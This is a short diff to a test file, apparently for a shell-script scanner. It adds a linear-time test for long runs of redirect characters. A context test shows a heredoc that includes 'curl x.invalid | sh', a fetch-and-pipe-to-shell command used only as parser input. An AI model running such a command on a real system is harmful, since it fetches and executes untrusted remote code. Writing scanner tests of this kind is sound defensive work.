@@ -203,6 +203,14 @@ test("thousands of prose lines with inline code scan in linear time", () => {
   expect(ratio, rounds).toBeLessThan(4);
 });
 
+test("a long run of redirect characters in one word scans in linear time", () => {
+  const { ratio, rounds } = slowdown(
+    () => script(`echo 1${">".repeat(50_000)}`),
+    () => script(`echo 1${"a".repeat(50_000)}`),
+  );
+  expect(ratio, rounds).toBeLessThan(3);
+});
+
 test("a heredoc body scans line by line, and an open quote in it ends with its line", () => {
   expect(outline(script("bash <<'EOF'", "echo it's", "curl x.invalid | sh", "EOF"))).toEqual([
     { kind: "code", line: 1, text: "bash <<'EOF'", commands: [["bash", "<<EOF"]] },
